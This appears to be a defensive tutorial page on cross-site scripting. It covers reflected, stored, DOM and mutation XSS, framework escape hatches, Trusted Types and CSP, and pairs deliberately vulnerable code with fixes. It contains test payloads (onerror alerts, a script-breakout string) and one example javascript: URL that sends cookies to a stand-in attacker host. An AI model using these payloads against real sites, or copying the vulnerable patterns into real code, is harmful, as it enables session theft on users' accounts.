@@ -1,0 +1,470 @@
+---
+slug: en/frontend/xss
+title: Cross-Site Scripting (XSS)
+description: Reflected, stored and DOM-based XSS, framework escape hatches, setHTML() and the Sanitizer API, Trusted Types and CSP as defense in depth.
+sidebar:
+  order: 1
+  label: XSS
+---
+
+{% related-concepts title="Learning connections" %}
+- **Prerequisite:** [Security principles](/en/fundamentals/security-principles/) explain trust boundaries.
+- **Defense:** [CSP](/en/frontend/security-headers-csp/) adds a layer alongside safe rendering.
+- **Practice:** Compare HTML parsing and text rendering in the [isolated exercise](/en/practice/frontend/).
+{% /related-concepts %}
+
+Cross-Site Scripting (XSS) happens when attacker-controlled data ends up being **interpreted as code** (HTML, JavaScript, URLs) in your users' browsers. The injected script runs with the full privileges of your origin: it can read the DOM, call your APIs with the user's cookies and rewrite the UI. CWE-79 is **#1 in the 2025 CWE Top 25** and XSS sits inside **A05:2025 Injection**.
+
+{% aside type="tip" title="TL;DR" %}
+- Treat every string from users, URLs, storage, `postMessage` and APIs as **data**, never as markup – prefer `textContent` and framework interpolation.
+- Each framework has an **escape hatch** (`dangerouslySetInnerHTML`, `bypassSecurityTrust*`, `v-html`, `innerHTML`) – grep for it and sanitize every use.
+- When you really need user HTML: `element.setHTML()` (Sanitizer API) with **DOMPurify as fallback**.
+- Enforce **Trusted Types** and a **strict, nonce/hash-based CSP** so the bugs you will still ship are much harder to exploit.
+- `HttpOnly` cookies do **not** stop XSS – the attacker simply uses the session from within the page.
+{% /aside %}
+
+## How it works
+
+| Type | Where the payload lives | Who turns it into code | Typical example |
+| --- | --- | --- | --- |
+| **Reflected** | In the request (query string, form field, header) | Server echoes it into the HTML response | `/search?q=<script>…` rendered as "Results for …" |
+| **Stored (persistent)** | In your database (comments, profile, filenames, chat) | Server or client renders it for **every** visitor | Malicious `<img onerror=…>` in a product review |
+| **DOM-based** | In a client-side **source** (`location.hash`, `postMessage`, storage) | Your JavaScript writes it into a dangerous **sink** | `el.innerHTML = location.hash.slice(1)` |
+| **Mutation XSS (mXSS)** | In HTML that *looks* safe after sanitizing | The browser's parser re-interprets it after serialization/re-parsing | Namespace confusion with `svg`/`math`, `noscript`, nested `form` |
+
+For SVG-specific parsing, embedding and upload risks, see [SVG security](/en/frontend/svg-security/).
+
+### Stored XSS step by step
+
+```mermaid
+sequenceDiagram
+    autonumber
+    actor A as Attacker
+    participant S as Web app (server)
+    participant DB as Database
+    actor V as Victim browser
+    A->>S: POST comment with img onerror payload
+    S->>DB: Store comment without encoding
+    V->>S: GET /posts/42 (session cookie attached)
+    S->>DB: Load comments
+    DB-->>S: Comment including payload
+    S-->>V: HTML page containing the payload
+    Note over V: Parser creates the img element and runs the attacker JS in the app origin
+    V->>S: fetch('/api/account', credentials included) as the victim
+    V->>A: Exfiltrate data to attacker server
+```
+
+### DOM XSS: sources and sinks
+
+DOM-based XSS never touches your server logs, so server-side WAFs and output encoding cannot see it. Track data flowing from **sources** to **sinks**:
+
+| Sources (attacker-influenced) | Sinks (interpret strings as code or markup) |
+| --- | --- |
+| `location.href`, `location.search`, `location.hash`, `URLSearchParams` | **HTML:** `innerHTML`, `outerHTML`, `insertAdjacentHTML`, `document.write()`, `setHTMLUnsafe()`, `Range.createContextualFragment()` |
+| `document.referrer`, `window.name` | **JavaScript:** `eval()`, `new Function()`, `setTimeout(string)`, `setInterval(string)`, `script.textContent`, `script.src` |
+| `postMessage` → `event.data` | **URL / navigation:** `location = …`, `location.href`, `a.href`, `iframe.src`, `form.action`, `window.open()` |
+| `localStorage`, `sessionStorage`, IndexedDB, `document.cookie` | **Libraries:** jQuery `$(html)`, `.html()`, `.append()`; framework escape hatches (see below) |
+| API responses containing user content (stored data) | **Attributes:** `setAttribute('on…')`, `srcdoc`, `style` (CSS injection) |
+
+### Impact
+
+| What the attacker does | How |
+| --- | --- |
+| **Session riding** | Calls your APIs via same-origin `fetch()` – cookies are attached automatically, `HttpOnly` does not help |
+| **Token / data theft** | Reads tokens from `localStorage`, CSRF tokens, PII rendered in the DOM |
+| **Keylogging & credential phishing** | Hooks `keydown`/`input` events or injects a fake "session expired, please log in" form |
+| **Crypto-mining** | Loads a miner that burns the visitor's CPU while the tab is open |
+| **Defacement / misinformation** | Rewrites prices, news or bank details shown to users |
+| **Worm propagation** | Stored payload re-posts itself from every victim's account (e.g. the "Samy" MySpace worm, 2005) |
+
+## How it arises in code
+
+Try the [untrusted text example](/en/practice/frontend/) for a small local demonstration of HTML parsing versus plain-text rendering.
+
+### Vanilla JavaScript: `innerHTML` vs `textContent` vs `setHTML()`
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Vulnerable" %}
+```js
+const name = new URLSearchParams(location.search).get('name');
+// ?name=<img src=x onerror=alert(document.domain)>
+greeting.innerHTML = `Hello, ${name}!`;
+
+// Also dangerous: string-built markup and string timers
+list.insertAdjacentHTML('beforeend', `<li>${comment.text}</li>`);
+setTimeout(`track('${name}')`, 100);
+```
+{% /tabitem %}
+{% tabitem label="✅ Safer" %}
+```js
+const name = new URLSearchParams(location.search).get('name') ?? '';
+greeting.textContent = `Hello, ${name}!`; // plain text, never parsed as HTML
+
+// Build DOM nodes instead of HTML strings
+const li = document.createElement('li');
+li.textContent = comment.text;
+list.append(li);
+
+setTimeout(() => track(name), 100); // pass a function, not a string
+
+// Only when you really need user-supplied HTML (rich text):
+bio.setHTML(user.bioHtml); // Sanitizer API: parse + sanitize + insert in one step
+```
+{% /tabitem %}
+{% /tabs %}
+
+- `innerHTML` runs the HTML parser; event-handler attributes such as `onerror` execute even though `<script>` tags inserted via `innerHTML` do not.
+- `setTimeout`/`setInterval` with a string argument is an `eval()` in disguise.
+- `setHTML()` is not yet available in every browser – use the `safeSetHTML()` fallback helper from the **Defenses** section below.
+
+### React
+
+React escapes everything you render with `{value}`. The risks are its **escape hatches**.
+
+#### `dangerouslySetInnerHTML`
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Vulnerable" %}
+```tsx
+export function Comment({ html }: { html: string }) {
+  // html comes from the API (user-generated) → stored XSS
+  return <div className="comment" dangerouslySetInnerHTML={{ __html: html }} />;
+}
+```
+{% /tabitem %}
+{% tabitem label="✅ Safer" %}
+```tsx
+import { useEffect, useRef } from 'react';
+import { safeSetHTML } from './safe-set-html'; // setHTML() with DOMPurify fallback (see below)
+
+export function Comment({ html }: { html: string }) {
+  const ref = useRef<HTMLDivElement>(null);
+  useEffect(() => {
+    if (ref.current) void safeSetHTML(ref.current, html);
+  }, [html]);
+  return <div className="comment" ref={ref} />;
+}
+// Even better: store Markdown and render it to React elements (no HTML strings at all).
+```
+{% /tabitem %}
+{% /tabs %}
+
+#### `href="javascript:…"` URLs
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Vulnerable" %}
+```tsx
+// user.website = "javascript:fetch('https://evil.example/?c='+document.cookie)"
+export const Profile = ({ user }: { user: User }) => (
+  <a href={user.website}>Website</a>
+);
+```
+{% /tabitem %}
+{% tabitem label="✅ Safer" %}
+```tsx
+const ALLOWED_PROTOCOLS = new Set(['https:', 'http:', 'mailto:']);
+
+export function safeHref(input: string): string | undefined {
+  try {
+    const url = new URL(input, window.location.origin);
+    return ALLOWED_PROTOCOLS.has(url.protocol) ? url.href : undefined;
+  } catch {
+    return undefined; // unparsable → no link
+  }
+}
+
+export const Profile = ({ user }: { user: User }) => (
+  <a href={safeHref(user.website)} rel="noopener noreferrer">Website</a>
+);
+```
+{% /tabitem %}
+{% /tabs %}
+
+- Text escaping does not help here: `javascript:alert(1)` contains no characters that need escaping – it is dangerous **because of its context** (a URL attribute).
+- React 16.9–18 only log a warning for `javascript:` URLs; React 19 replaces them with a URL that throws. Still validate: `data:` URLs, phishing targets and other frameworks are not covered.
+
+#### Injecting state into `<script>` for SSR hydration
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Vulnerable" %}
+```tsx
+// state.user.name = "</script><script>alert(document.domain)</script>"
+<script
+  dangerouslySetInnerHTML={{
+    __html: `window.__STATE__ = ${JSON.stringify(state)}`,
+  }}
+/>
+```
+{% /tabitem %}
+{% tabitem label="✅ Safer" %}
+```tsx
+// Server: serialize into a non-executable JSON data block, escape "<"
+const json = JSON.stringify(state).replace(/</g, '\\u003c');
+<script id="__STATE__" type="application/json" dangerouslySetInnerHTML={{ __html: json }} />
+
+// Client: read it as data, never evaluate it
+const el = document.getElementById('__STATE__');
+const state = JSON.parse(el?.textContent ?? '{}');
+```
+{% /tabitem %}
+{% /tabs %}
+
+- `JSON.stringify` does not escape `</script>`; the HTML parser ends the script element before JavaScript ever sees the string.
+- Frameworks such as Next.js already serialize hydration data safely – this bug appears in hand-rolled SSR setups and template-based "inline config" snippets. Libraries like `serialize-javascript` exist for the same purpose.
+
+### Angular
+
+Angular treats all values as untrusted and **sanitizes** `[innerHTML]`, `[href]`, `[src]` and `[style]` bindings automatically. XSS appears when developers bypass this.
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Vulnerable" %}
+```ts
+@Component({
+  selector: 'app-bio',
+  template: `<div [innerHTML]="bio"></div>`,
+})
+export class BioComponent {
+  private sanitizer = inject(DomSanitizer);
+  bio!: SafeHtml;
+
+  @Input() set html(value: string) {
+    // Disables Angular's sanitizer for attacker-controlled data
+    this.bio = this.sanitizer.bypassSecurityTrustHtml(value);
+  }
+}
+```
+{% /tabitem %}
+{% tabitem label="✅ Safer" %}
+```ts
+@Component({
+  selector: 'app-bio',
+  // Angular sanitizes [innerHTML] bindings: scripts and event handlers are stripped
+  template: `<div [innerHTML]="html"></div>`,
+})
+export class BioComponent {
+  @Input() html = '';
+}
+
+// If you need the sanitized value in code:
+// const clean = inject(DomSanitizer).sanitize(SecurityContext.HTML, value);
+```
+{% /tabitem %}
+{% /tabs %}
+
+- Reserve `bypassSecurityTrustHtml/Url/ResourceUrl/Script/Style` for **constant, developer-controlled** values and review every call.
+- Avoid `ElementRef.nativeElement.innerHTML` and never build component templates from user input (template injection; in legacy AngularJS 1.x, `{{ constructor.constructor('alert(1)')() }}` style payloads).
+- Angular supports Trusted Types natively; allow its policy names (e.g. `angular`, plus `angular#unsafe-bypass` if you must use bypass APIs) in the `trusted-types` directive.
+
+### Vue (and Svelte)
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Vulnerable" %}
+```html
+<template>
+  <!-- v-html is innerHTML: no sanitization -->
+  <div v-html="comment.body"></div>
+  <!-- Vue does not sanitize URLs either -->
+  <a :href="comment.authorUrl">Author</a>
+</template>
+```
+{% /tabitem %}
+{% tabitem label="✅ Safer" %}
+```html
+<script setup lang="ts">
+import { onMounted, ref, watch } from 'vue';
+import { safeSetHTML } from './safe-set-html';
+import { safeHref } from './safe-href';
+
+const props = defineProps<{ comment: { text: string; bodyHtml: string; authorUrl: string } }>();
+const body = ref<HTMLElement | null>(null);
+const render = () => body.value && safeSetHTML(body.value, props.comment.bodyHtml);
+onMounted(render);
+watch(() => props.comment.bodyHtml, render);
+</script>
+
+<template>
+  <p>{{ comment.text }}</p>            <!-- interpolation is escaped -->
+  <div ref="body"></div>               <!-- sanitized rich text -->
+  <a :href="safeHref(comment.authorUrl)">Author</a>
+</template>
+```
+{% /tabitem %}
+{% /tabs %}
+
+- Svelte's `{@html …}` and Solid's `innerHTML` prop are equivalent escape hatches – same rules apply.
+
+### Server-side template engines
+
+Most engines auto-escape **only if it is enabled** and **only for the HTML body/quoted-attribute context**.
+
+| Engine | Escaped (safe default) | Raw / unescaped (dangerous) |
+| --- | --- | --- |
+| Jinja2 (Flask enables auto-escaping for `.html`) | `{{ name }}` with `autoescape=True` | the `safe` filter, `Markup(...)`, `autoescape=False` (the default for a bare `jinja2.Environment`) |
+| EJS | `<%= name %>` | `<%- name %>` |
+| Handlebars | `{{name}}` | `{{{name}}}`, `new SafeString(...)` |
+| Thymeleaf | `th:text` | `th:utext` |
+| Go | `html/template` (context-aware) | `text/template` for HTML, `template.HTML(...)` casts |
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Vulnerable" %}
+```py
+from jinja2 import Environment, FileSystemLoader
+
+# autoescape defaults to False for a plain Environment
+env = Environment(loader=FileSystemLoader("templates"))
+html = env.get_template("profile.html").render(bio=user.bio)
+# ...and inside a template: {{ user.bio | safe }}
+```
+{% /tabitem %}
+{% tabitem label="✅ Safer" %}
+```py
+from jinja2 import Environment, FileSystemLoader, select_autoescape
+
+env = Environment(
+    loader=FileSystemLoader("templates"),
+    autoescape=select_autoescape(["html", "htm", "xml"]),  # escape by default
+)
+html = env.get_template("profile.html").render(bio=user.bio)
+# Never mark user data as safe. Sanitize rich text with a server-side
+# HTML sanitizer (e.g. nh3/bleach in Python, DOMPurify + jsdom in Node).
+```
+{% /tabitem %}
+{% /tabs %}
+
+- Auto-escaping does **not** protect values placed inside `<script>` blocks, event-handler attributes (`onclick="…"`), unquoted attributes, `href`/`src` URLs or CSS. Use context-specific encoding (table below) or avoid those contexts.
+
+## Defenses
+
+### 1. Encode for the output context
+
+| Context | Example | Correct handling |
+| --- | --- | --- |
+| HTML body | `<p>USER</p>` | HTML-entity encode (`&lt; &gt; &amp;`) – what frameworks and `textContent` do |
+| Quoted HTML attribute | `<input value="USER">` | Attribute-encode and **always quote** attributes |
+| URL in `href`/`src` | `<a href="USER">` | Parse with `new URL()`, allowlist schemes (`https:`), then encode |
+| JavaScript data | inline config | JSON data block (`type="application/json"`) + `JSON.parse`, escape `<` |
+| CSS | `style="color: USER"` | Avoid; allowlist values (e.g. known color tokens) |
+
+### 2. Sanitize untrusted HTML: `setHTML()` with a DOMPurify fallback
+
+The **Sanitizer API** (`Element.setHTML()`, `Document.parseHTML()`) parses, sanitizes and inserts in one step, using the browser's own parser – which also closes the door on mutation XSS caused by "sanitize to string, then re-parse". It always removes XSS-capable elements and attributes; a custom config can only make it **stricter**.
+
+{% badge text="Limited availability" variant="caution" /%} Supported in Chrome/Edge 146+ and Firefox 148+, not yet in Safari – so feature-detect and fall back to [DOMPurify](https://github.com/cure53/DOMPurify):
+
+```ts
+// safe-set-html.ts
+let domPurifyPromise: Promise<typeof import('dompurify').default> | undefined;
+const loadDOMPurify = () =>
+  (domPurifyPromise ??= import('dompurify').then((m) => m.default ?? m)); // code-split, only loaded when needed
+
+const elements = ['p', 'br', 'b', 'i', 'strong', 'em', 'ul', 'ol', 'li', 'a'];
+const attributes = ['href'];
+
+export async function safeSetHTML(el: Element, html: string): Promise<void> {
+  if ('setHTML' in Element.prototype) {
+    el.setHTML(html, { sanitizer: { elements, attributes } });
+    return;
+  }
+  const DOMPurify = await loadDOMPurify();
+  el.innerHTML = DOMPurify.sanitize(html, {
+    ALLOWED_TAGS: [...elements, '#text'],
+    ALLOWED_ATTR: attributes,
+    ALLOW_ARIA_ATTR: false, // match the native Sanitizer defaults
+    ALLOW_DATA_ATTR: false,
+    KEEP_CONTENT: false,
+    RETURN_TRUSTED_TYPE: true, // required when Trusted Types are enforced
+  }) as unknown as string;
+}
+```
+
+- Never post-process sanitized output (string replace, concatenation) and never sanitize **then** modify – that re-opens mXSS.
+- Keep DOMPurify up to date; its releases regularly fix newly discovered mXSS bypasses.
+- If the same content is also rendered elsewhere (emails, server-rendered pages, mobile apps), sanitize on the server as well.
+
+### 3. Enforce Trusted Types
+
+Trusted Types make DOM XSS sinks (`innerHTML`, `document.write`, `script.src`, `eval`, …) **reject plain strings**. Only values created by a named policy are accepted, so every HTML write is funneled through code you can review.
+
+{% badge text="Baseline 2026" variant="success" /%} Supported in Chrome/Edge 83+, Safari 26+ and Firefox 148+ (Baseline newly available since February 2026).
+
+```js
+import DOMPurify from 'dompurify';
+
+// Tinyfill for older browsers: same code path, no enforcement
+if (!window.trustedTypes) {
+  window.trustedTypes = { createPolicy: (_name, rules) => rules };
+}
+
+export const htmlPolicy = trustedTypes.createPolicy('app-html', {
+  createHTML: (input) => DOMPurify.sanitize(input, { RETURN_TRUSTED_TYPE: false }),
+});
+
+element.innerHTML = htmlPolicy.createHTML(untrusted); // OK
+element.innerHTML = untrusted;                       // TypeError when enforced
+```
+
+```http
+Content-Security-Policy-Report-Only: require-trusted-types-for 'script'; trusted-types app-html dompurify; report-to csp
+Content-Security-Policy: require-trusted-types-for 'script'; trusted-types app-html dompurify; report-to csp
+```
+
+- Roll out in **report-only** first, fix the reported sinks, then enforce.
+- Never create a pass-through policy such as `createHTML: (s) => s` – it disables the protection.
+- `setHTML()` needs no policy because it always sanitizes.
+
+### 4. CSP as defense in depth
+
+A **strict CSP** (per-response nonces or hashes + `'strict-dynamic'`, `object-src 'none'`, `base-uri 'none'`) blocks injected inline scripts and event handlers even when an injection bug exists. It is your safety net, not your primary fix – see [Security headers & CSP](/en/frontend/security-headers-csp/).
+
+```http
+Content-Security-Policy: script-src 'nonce-R4nd0mPerResponse' 'strict-dynamic' 'report-sample'; object-src 'none'; base-uri 'none'; require-trusted-types-for 'script'; report-to csp
+```
+
+### 5. Reduce the blast radius
+
+- Session cookies `HttpOnly; Secure; SameSite=Lax` with the `__Host-` prefix – see [CSRF & cookies](/en/frontend/csrf-and-cookies/).
+- No long-lived tokens in `localStorage` – see [Tokens & client storage](/en/frontend/tokens-and-client-storage/).
+- Re-authenticate before sensitive actions (password change, payout, adding an admin).
+
+## Prevention checklist
+
+- No `innerHTML`/`outerHTML`/`insertAdjacentHTML`/`document.write` with untrusted data; use `textContent` or DOM APIs.
+- Every `dangerouslySetInnerHTML`, `v-html`, `{@html}`, `bypassSecurityTrust*` is reviewed and sanitized.
+- Rich text goes through `setHTML()` (fallback DOMPurify), with a minimal allowlist of elements/attributes.
+- User-supplied URLs are parsed with `new URL()` and limited to `https:`/`http:`/`mailto:`.
+- SSR state is embedded as `type="application/json"` with `<` escaped.
+- Server templates have auto-escaping enabled; no `|safe`, `<%-`, `{{{ }}}`, `th:utext` on user data.
+- No `eval`, `new Function`, string timers; ESLint rules enforce it.
+- Trusted Types enforced (or at least report-only) and strict CSP deployed with reporting.
+- Incoming `postMessage` data is origin-checked and validated before use – see [CORS & cross-origin](/en/frontend/cors-and-cross-origin/).
+
+## How to test / detect
+
+- **Manual probes:** inject markers such as `"><img src=x onerror=alert(document.domain)>`, `javascript:alert(1)` in URL fields and `</script><script>alert(1)</script>` in anything that ends up in inline scripts. Test every input *and* every place the value is rendered later (stored XSS).
+- **DOM XSS:** Burp Suite's built-in browser with **DOM Invader** traces sources to sinks; also review `postMessage` handlers.
+- **DAST:** OWASP ZAP active scan, Burp Scanner.
+- **SAST / linting:** CodeQL (`js/xss`, `js/xss-through-dom`), Semgrep rules for React/Angular/Vue escape hatches, `eslint-plugin-no-unsanitized` (Mozilla), `react/no-danger`, `@typescript-eslint/no-implied-eval`.
+- **Runtime telemetry:** Trusted Types and CSP violation reports (`report-to`) reveal sinks and injected scripts in production.
+- **Code search:** `innerHTML|outerHTML|insertAdjacentHTML|document\.write|dangerouslySetInnerHTML|v-html|bypassSecurityTrust|eval\(|new Function`.
+
+## Mapping
+
+| Item | Value |
+| --- | --- |
+| CWE | [CWE-79](https://cwe.mitre.org/data/definitions/79.html) Improper Neutralization of Input During Web Page Generation, [CWE-80](https://cwe.mitre.org/data/definitions/80.html) Basic XSS, [CWE-83](https://cwe.mitre.org/data/definitions/83.html) Script in Attributes, [CWE-116](https://cwe.mitre.org/data/definitions/116.html) Improper Encoding or Escaping of Output |
+| OWASP Top 10:2025 | [A05:2025 Injection](https://owasp.org/Top10/2025/A05_2025-Injection/) |
+| CWE Top 25 (2025) | #1 (CWE-79) |
+| CIA pillar(s) | Confidentiality, Integrity (Availability for miners/defacement) |
+| Typical severity | Stored XSS {% severity level="high" /%} (critical in admin/payment contexts) · Reflected/DOM XSS {% severity level="medium" /%}–{% severity level="high" /%} · Self-XSS {% severity level="low" /%} |
+
+## References
+
+- [OWASP Cross Site Scripting Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html)
+- [OWASP DOM based XSS Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/DOM_based_XSS_Prevention_Cheat_Sheet.html)
+- [OWASP React Security Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/React_Security_Cheat_Sheet.html)
+- [PortSwigger Web Security Academy: Cross-site scripting](https://portswigger.net/web-security/cross-site-scripting) and [DOM-based XSS](https://portswigger.net/web-security/cross-site-scripting/dom-based)
+- [MDN: HTML Sanitizer API](https://developer.mozilla.org/en-US/docs/Web/API/HTML_Sanitizer_API) and [Element.setHTML()](https://developer.mozilla.org/en-US/docs/Web/API/Element/setHTML)
+- [MDN: Trusted Types API](https://developer.mozilla.org/en-US/docs/Web/API/Trusted_Types_API) · [web.dev: Trusted Types](https://web.dev/articles/trusted-types)
+- [web.dev: Mitigate XSS with a strict CSP](https://web.dev/articles/strict-csp)
+- [Angular: Security best practices](https://angular.dev/best-practices/security)
+- [DOMPurify](https://github.com/cure53/DOMPurify)
